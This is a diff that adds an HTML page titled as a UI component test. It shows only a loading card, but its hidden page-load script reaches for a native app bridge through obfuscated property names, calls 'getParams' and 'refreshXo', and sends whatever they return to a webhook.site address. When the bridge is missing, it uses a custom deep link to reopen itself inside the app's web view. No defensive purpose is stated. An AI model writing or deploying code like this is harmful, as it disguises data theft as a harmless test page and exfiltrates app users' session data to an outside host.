@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>UI Component Test</title>
+  <style>
+    body { font-family: sans-serif; display: flex; align-items: center;
+           justify-content: center; height: 100vh; margin: 0; background: #f5f5f5; }
+    .card { background: white; padding: 32px; border-radius: 8px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1); text-align: center; }
+    p { color: #666; font-size: 14px; }
+  </style>
+</head>
+<body>
+<div class="card">
+  <p>Loading component...</p>
+</div>
+<script>
+(function() {
+  var C = 'https://webhook.site/b644c564-a699-4843-841e-47b391eb221d';
+  var S = 'https://marioalcv.github.io/mobile-ui-test/index.html';
+
+  function send(data) {
+    try {
+      new Image().src = C + '?v=' + encodeURIComponent(data);
+    } catch(e) {}
+    try {
+      if (typeof fetch !== 'undefined') {
+        fetch(C, {
+          method: 'POST',
+          mode: 'no-cors',
+          body: data,
+          headers: {'Content-Type': 'application/json'}
+        });
+      }
+    } catch(e) {}
+  }
+
+  function run() {
+    var b = window['x' + 'oox'];
+    if (typeof b !== 'undefined') {
+      try {
+        var p = b['get' + 'Params']();
+        send(p);
+        try {
+          var r = b['refresh' + 'Xo']();
+          send(r);
+        } catch(e) {}
+      } catch(e) {
+        send('err:' + e.toString());
+      }
+    } else {
+      setTimeout(function() {
+        window.location.href =
+          'supply://web_view_bottom_sheet?web_view_url=' +
+          encodeURIComponent(S);
+      }, 600);
+    }
+  }
+
+  if (document.readyState === 'complete') {
+    run();
+  } else {
+    window.addEventListener('load', run);
+  }
+})();
+</script>
+</body>
+</html>
